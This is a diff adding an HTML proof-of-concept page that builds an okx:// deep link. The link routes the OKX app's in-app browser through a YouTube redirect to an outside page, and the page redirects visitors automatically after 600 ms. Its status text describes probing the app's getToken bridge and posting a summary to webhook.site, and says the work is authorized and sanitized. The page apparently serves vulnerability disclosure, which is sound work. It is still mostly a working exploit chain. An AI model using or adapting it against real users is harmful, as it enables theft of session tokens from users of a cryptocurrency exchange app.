@@ -1,0 +1,35 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OKX lookup proof</title>
+<style>
+  body { max-width: 42rem; margin: 2rem auto; padding: 0 1rem; font: 18px/1.5 system-ui, sans-serif; }
+  a { display: inline-block; padding: .8rem 1rem; border: 1px solid; border-radius: .6rem; }
+  pre { white-space: pre-wrap; overflow-wrap: anywhere; }
+</style>
+<h1>OKX lookup proof</h1>
+<p><a id="open">Continue in OKX WebActivity</a></p>
+<pre id="status">Preparing safe summary route…</pre>
+<script>
+(() => {
+  'use strict';
+  const params = new URLSearchParams(location.search);
+  const proof = new URL('https://secnge.github.io/ok/okx-popup');
+  const youtube = new URL('https://www.youtube.com/redirect');
+  youtube.searchParams.set('q', proof.href);
+  const route = `okx://app/web?url=${encodeURIComponent(youtube.href)}&telegram=true`;
+  const link = document.querySelector('#open');
+  link.href = route;
+  document.querySelector('#status').textContent = [
+    `proof=${proof.href}`,
+    'target=https://www.okx.com/robots.txt',
+    'delivery=OKX WebActivity via one YouTube Go To Site tap',
+    'summary=getToken type/presence/length only',
+    'summaryWebhook=webhook.site (authorized; sanitized fields only)',
+    'rawTokenPrinted=false',
+    'rawTokenPersisted=false',
+    'rawTokenTransmitted=false',
+  ].join('\n');
+  if (!params.has('manual')) setTimeout(() => location.href = route, 600);
+})();
+</script>
